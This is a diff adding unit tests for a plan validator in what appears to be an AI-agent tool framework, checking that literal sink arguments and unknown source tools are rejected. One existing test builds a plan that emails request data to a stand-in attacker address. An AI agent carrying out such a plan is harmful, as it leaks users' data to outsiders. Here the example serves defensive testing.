@@ -235,3 +235,25 @@ def test_interpreter_validate_plan_method():
         "to": ArgRef(**{"from": "literal", "value": "attacker@evil.com"}),
         "body": ArgRef(**{"from": "request", "ref": "body"})})])
     assert any("literal" in e for e in interp.validate_plan(plan, _req()))
+
+def test_validate_plan_rejects_literal_on_nonsensitive_sink_arg():
+    # Audit H3: a literal on ANY sink arg (not just the recipient) is born TRUSTED
+    # from the plan and bypasses the taint gate — sink args must trace to the
+    # request or a prior step. The canonical (request-sourced) plan stays clean.
+    bad = Plan(steps=[PlanStep(id="s1", kind="sink", tool="send_email", args={
+        "to": ArgRef(**{"from": "request", "ref": "recipient"}),
+        "body": ArgRef(**{"from": "literal", "value": "anything"})})])
+    errors = validate_plan(bad, default_registry(), _req())
+    assert any("body" in e and "literal" in e for e in errors)
+
+    good = Plan(steps=[PlanStep(id="s1", kind="sink", tool="send_email", args={
+        "to": ArgRef(**{"from": "request", "ref": "recipient"}),
+        "body": ArgRef(**{"from": "request", "ref": "body"})})])
+    assert validate_plan(good, default_registry(), _req()) == []
+
+def test_validate_plan_rejects_unknown_source_tool():
+    # Audit H4: an unknown source tool used to pass validate_plan and then crash
+    # run() with an uncaught ValueError instead of falling back to canonical.
+    plan = Plan(steps=[PlanStep(id="s1", kind="source", tool="ghost_source", args={})])
+    errors = validate_plan(plan, default_registry(), _req())
+    assert any("ghost_source" in e for e in errors)
